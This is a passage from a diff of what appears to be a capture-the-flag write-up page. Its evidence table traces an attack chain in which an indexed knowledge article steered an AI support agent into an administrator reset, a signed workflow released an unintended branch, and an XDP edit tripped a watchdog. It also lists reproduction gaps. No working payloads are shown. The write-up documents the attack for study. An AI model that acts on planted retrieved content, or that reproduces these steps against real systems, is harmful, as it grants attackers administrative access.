+					<td>Indexed AURORA article; <code>agent: internal_support</code> and <code>support_route_authorized</code></td>
+					<td>Retrieved knowledge affected the routing boundary</td>
+					<td>Exact prompt/ranking internals are opaque</td>
+			</tr>
+			<tr>
+					<td>Agent tool execution</td>
+					<td><code>support_operation_completed</code>; administrator login succeeded</td>
+					<td>The reset changed usable administrator state</td>
+					<td>No underlying tool audit trace captured</td>
+			</tr>
+			<tr>
+					<td>Signed workflow to authorized release</td>
+					<td><code>main-maintenance</code> OIDC claims, skipped Gitea deploy, Relay accepted branch</td>
+					<td>Release policy authorized an unintended branch identity</td>
+					<td>Exact verifier matcher source unavailable</td>
+			</tr>
+			<tr>
+					<td>Short marker to watchdog</td>
+					<td><code>FROS</code> source edit; XDP code; <code>fg_status[0]</code> 0 → 4; incident event</td>
+					<td>Four counted aborts and watchdog activation</td>
+					<td>No raw packet capture from HIL run</td>
+			</tr>
+			<tr>
+					<td>Program-array repair</td>
+					<td>Live IDs 228/229, program-array dump before/after</td>
+					<td>Slot 1 restored to approved <code>fg_fs_audit</code></td>
+					<td>Runtime program IDs vary by session</td>
+			</tr>
+			<tr>
+					<td>Manual emergency stop</td>
+					<td>Uplink armed, PCB verified, stop completed, mission result</td>
+					<td>Mission completed with Command Core denied</td>
+					<td>None material to challenge outcome</td>
+			</tr>
+	</tbody>
+</table>
+<p>The high-value <strong>reproduction gaps</strong> should remain explicit: the badge exchange and manual cookie mutation are now documented from screenshots, but the exact server-side badge validator and Relay verifier source have not been recovered; the <strong>successful LDAP payload and success response are now documented verbatim</strong>. I would rather identify those gaps than publish plausible-looking strings as facts. In a reset challenge instance, the remaining badge-request and verifier-code evidence would be the most valuable additions; the successful LDAP input and response are already recorded.</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
